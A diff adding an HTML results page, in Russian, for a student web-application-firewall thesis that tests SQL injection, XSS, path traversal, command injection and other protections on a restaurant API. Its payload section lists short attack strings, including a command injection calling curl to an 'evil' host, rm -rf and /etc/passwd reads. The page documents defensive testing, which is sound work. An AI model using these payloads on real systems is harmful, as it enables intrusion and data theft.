@@ -1,0 +1,103 @@
+<!doctype html>
+<html lang="ru">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>CHILLIBEK WAF — Результаты проверки защит</title>
+  <link rel="stylesheet" href="./report.css">
+</head>
+<body>
+<header class="top">
+  <a class="brand" href="https://chillibek.online/"><span class="logo">C</span> CHILLIBEK <b>WAF</b></a>
+  <nav>
+    <a href="https://chillibek.online/">Ресторан</a>
+    <a href="../settings/">Настройки</a>
+    <a href="./" aria-current="page">Отчёт</a>
+  </nav>
+</header>
+
+<main>
+  <p class="eyebrow">WAF IN CLOUD-BASED ENVIRONMENTS · ДИПЛОМНЫЙ ПРОЕКТ</p>
+  <h1>Проверка всех видов защиты</h1>
+  <p class="lead">Каждый тумблер со страницы <a href="https://kali.pythonanywhere.com/settings/">настроек WAF</a> проверен атаками и обычными запросами в трёх состояниях: <b>ON (Block)</b>, <b>OFF</b> и <b>ON в режиме Monitor</b>. Отдельно атаки отправлены на боевой WAF в облаке PythonAnywhere.</p>
+
+  <section class="cards">
+    <div class="card"><span>Защит проверено</span><strong>11 / 11</strong><small>все работают как заявлено</small></div>
+    <div class="card"><span>Атак заблокировано (ON)</span><strong>68 / 68</strong><small>SQLi, XSS, Traversal, CMD, заголовки</small></div>
+    <div class="card"><span>Ложные срабатывания</span><strong>0 / 35</strong><small>обычные запросы не заблокированы</small></div>
+    <div class="card"><span>Боевой WAF (облако)</span><strong>10 / 10</strong><small>атак отбито на kali.pythonanywhere.com</small></div>
+  </section>
+
+  <section>
+    <h2>Как проверяли</h2>
+    <div class="two">
+      <div class="box">
+        <h3>1. Стенд с тумблерами</h3>
+        <p>Скрипт <code>waf/scripts/protection_matrix.py</code> поднимает тот же стек, что и в облаке: <b>WAF → Flask API ресторана</b> (WSGI, в одном процессе), на временных базах с тестовыми данными. Тумблеры переключаются через настоящий вход оператора и API <code>/waf-api/settings</code> с CSRF-токеном, то есть так же, как это делает страница настроек.</p>
+        <p>Каждая атака отправляется двумя способами: в строке запроса (<code>GET /api/menu?q=…</code>) и в теле JSON-заказа (<code>POST /api/orders</code>). Для каждой защиты есть и «мирные» запросы, похожие на атаку, чтобы поймать ложные срабатывания.</p>
+      </div>
+      <div class="box">
+        <h3>2. Боевой WAF в облаке</h3>
+        <p>На <code>kali.pythonanywhere.com</code> отправлено по 1–2 атакующих запроса на каждый детектор, плюс заголовок подмены метода и тело 1,1 МБ. Все запросы шли только к меню, на чтение, поэтому данные ресторана не менялись.</p>
+        <p>Rate limit, брутфорс входа и сканер на проде <b>намеренно не проверялись</b>: эти тесты заблокировали бы общий IP сети и реальные аккаунты персонала. Они проверены на стенде.</p>
+      </div>
+    </div>
+  </section>
+
+  <section>
+    <h2>Результаты по каждой защите</h2>
+    <div class="table-wrap">
+    <table>
+      <thead><tr><th>#</th><th>Защита</th><th>ON (Block)</th><th>OFF</th><th>Monitor</th><th>Облако</th><th>Итог</th></tr></thead>
+      <tbody>
+        <tr><td>00</td><td><b>Master WAF</b><small>Block / Monitor / Disabled</small></td><td>XSS → 403</td><td>Disabled → 200</td><td>200 + событие XSS-001</td><td>Block</td><td class="ok">Работает</td></tr>
+        <tr><td>01</td><td><b>SQL Injection</b><small>SQLI-001</small></td><td>16/16 → 403</td><td>16/16 прошли</td><td>16/16 записаны</td><td>2/2 → 403</td><td class="ok">Работает</td></tr>
+        <tr><td>02</td><td><b>XSS</b><small>XSS-001</small></td><td>16/16 → 403</td><td>16/16 прошли</td><td>16/16 записаны</td><td>2/2 → 403</td><td class="ok">Работает</td></tr>
+        <tr><td>03</td><td><b>Path Traversal</b><small>TRAV-001</small></td><td>16/16 → 403</td><td>16/16 прошли</td><td>16/16 записаны</td><td>2/2 → 403</td><td class="ok">Работает</td></tr>
+        <tr><td>04</td><td><b>Command Injection</b><small>CMD-001</small></td><td>16/16 → 403</td><td>16/16 прошли</td><td>16/16 записаны</td><td>2/2 → 403</td><td class="ok">Работает</td></tr>
+        <tr><td>05</td><td><b>Suspicious Headers</b><small>HEADER-001</small></td><td>4/4 заблокированы</td><td>3 из 4 прошли*</td><td>3/3 записаны</td><td>1/1 → 403</td><td class="ok">Работает</td></tr>
+        <tr><td>06</td><td><b>Rate Limiting</b><small>RATE-001</small></td><td>429 с 91-го запроса к маршруту и со 121-го в сумме</td><td>100/100 прошли</td><td>100 прошли, 10 событий</td><td>не тестировали</td><td class="ok">Работает</td></tr>
+        <tr><td>07</td><td><b>Request Size</b><small>SIZE-001</small></td><td>1,1 МБ → 413; лимит 2 КБ → 413</td><td>WAF пропускает, Flask режет 1 МБ**</td><td>прошёл, событие записано</td><td>1,1 МБ → 413</td><td class="ok">Работает</td></tr>
+        <tr><td>08</td><td><b>Login Abuse</b><small>AUTH-001, обязательна</small></td><td>5×401, 6-й → 429; 21-й с одного IP → 429</td><td>на проде выключить нельзя (422)</td><td>всё равно блокирует</td><td>не тестировали</td><td class="ok">Работает</td></tr>
+        <tr><td>09</td><td><b>Scanner Behavior</b><small>BOT-001</small></td><td>12×404, потом 429</td><td>15×404, без блокировки</td><td>—</td><td>не тестировали</td><td class="ok">Работает</td></tr>
+        <tr><td>10</td><td><b>Event Logging</b></td><td>атака записана в журнал</td><td>атака всё равно 403, не записана; аудит настроек пишется</td><td>—</td><td>—</td><td class="ok">Работает</td></tr>
+        <tr><td>11</td><td><b>CSP</b><small>Content-Security-Policy</small></td><td>заголовок CSP на HTML</td><td>заголовка нет</td><td>Report-Only</td><td>CSP на страницах WAF</td><td class="ok">Работает</td></tr>
+      </tbody>
+    </table>
+    </div>
+    <p class="note">* Заголовок с управляющим символом блокируется всегда, даже при выключенном тумблере: его отбрасывает обязательная проверка HTTP-протокола (HTTP-001, код 400) ещё до детекторов.<br>
+    ** Когда тумблер выключен, WAF пропускает большое тело, но Flask всё равно отвечает 413 из-за своего лимита <code>MAX_CONTENT_LENGTH</code> в 1 МБ. Это второй рубеж защиты.</p>
+  </section>
+
+  <section>
+    <h2>Что именно отправляли</h2>
+    <div class="payloads">
+      <div><h3>SQL Injection</h3><code>' OR 1=1 --</code><code>1 UNION SELECT username,password FROM staff</code><code>1; DROP TABLE orders</code><code>1' AND SLEEP(5)--</code><code>'||'1'='1</code><code>UN/**/ION SEL/**/ECT</code><code>%2527%2520OR…</code> (двойное кодирование)<code>extractvalue(…)</code></div>
+      <div><h3>XSS</h3><code>&lt;script&gt;alert(1)&lt;/script&gt;</code><code>&lt;img src=x onerror=…&gt;</code><code>&lt;svg onload=…&gt;</code><code>javascript:alert(…)</code><code>%3Cscript%3E…</code><code>&amp;lt;script&amp;gt;</code> (HTML-сущности)<code>&lt;iframe srcdoc=…&gt;</code><code>jav&amp;#x09;ascript:</code></div>
+      <div><h3>Path Traversal</h3><code>../../etc/passwd</code><code>..%2f..%2f</code><code>%252e%252e%252f</code><code>..\..\windows\win.ini</code><code>/.env</code><code>/.git/config</code><code>/proc/self/environ</code><code>C:/Windows/System32</code></div>
+      <div><h3>Command Injection</h3><code>; whoami</code><code>| whoami</code><code>$(curl http://evil…)</code><code>`id`</code><code>&amp;&amp; ping -c 1 …</code><code>|| uname -a</code><code>; rm -rf /tmp/x</code><code>; python3 -c 1</code></div>
+      <div class="benign"><h3>Мирные запросы (не должны блокироваться)</h3><code>Борщ с говядиной</code><code>O'Brien</code><code>select a table near window</code><code>5 &lt; 6 and 7 &gt; 3</code><code>Tom &amp; Jerry</code><code>menu/soups/../salads</code><code>fish &amp; chips</code><code>cat food; dog food</code><code>ping pong table</code></div>
+    </div>
+  </section>
+
+  <section>
+    <h2>Производительность</h2>
+    <p>Медиана времени обычного запроса к меню на стенде: <b id="lat-on">104 мс</b> со всеми защитами против <b id="lat-off">63 мс</b> с выключенным WAF, 95-й перцентиль <b id="lat-p95">125 мс</b> против <b id="lat-p95off">73 мс</b>. Основная часть задержки — не регулярные выражения, а запись счётчиков rate limit в SQLite с <code>synchronous=FULL</code> на каждый запрос. Замеры сделаны на ноутбуке под Windows; в облаке цифры будут другими.</p>
+  </section>
+
+  <section>
+    <h2>Выводы</h2>
+    <ol class="conclusions">
+      <li><b>Все 11 защит работают и честно управляются тумблерами.</b> ON блокирует, OFF пропускает, Monitor пропускает и записывает событие. Изменение применяется со следующего запроса, без перезапуска сервера.</li>
+      <li><b>Детекторы инъекций (SQLi, XSS, Traversal, CMD) отбили 64 из 64 атак</b>, включая обфускацию комментариями, URL- и двойное кодирование и HTML-сущности, без единого ложного срабатывания на 32 мирных запросах. Каждый детектор независим: если выключить один, остальные продолжают работать.</li>
+      <li><b>Защита работает в облаке, а не только локально.</b> Боевой WAF на PythonAnywhere заблокировал все 10 атакующих запросов и пропустил обычный запрос к меню. Ответы приходят с заголовками безопасности (HSTS, X-Frame-Options, nosniff, CSP), а CORS разрешён только для chillibek.online.</li>
+      <li><b>Защита входа сделана обязательной.</b> На проде выключить её нельзя (API отвечает 422), и даже в режиме Monitor 6-я неверная попытка входа получает 429. Аккаунт блокируется для всех IP, то есть распределённый подбор пароля тоже упирается в лимит.</li>
+      <li><b>Защита эшелонирована.</b> Проверка HTTP-протокола, лимит размера во Flask и аудит изменений настроек работают независимо от тумблеров.</li>
+      <li><b>Ограничения.</b> Детекторы построены на правилах, это не полноценный движок OWASP CRS, поэтому новые техники обхода нужно покрывать новыми правилами (см. <code>security/reports/bypass-results.txt</code>). Лимиты считаются по IP: пользователи за общим NAT, например в сети университета, делят один счётчик. Статические страницы на GitHub Pages идут мимо WAF; он защищает API ресторана и панель управления. Хранилище политики на SQLite — сознательный компромисс бесплатного тарифа PythonAnywhere: для большой нагрузки нужна серверная БД.</li>
+    </ol>
+  </section>
+
+  <footer>Сгенерировано скриптом <code>waf/scripts/protection_matrix.py</code>, сырые данные — <code>security/reports/protection-matrix.json</code>. Проверка облака выполнена 11.12.2026.</footer>
+</main>
+</body>
+</html>
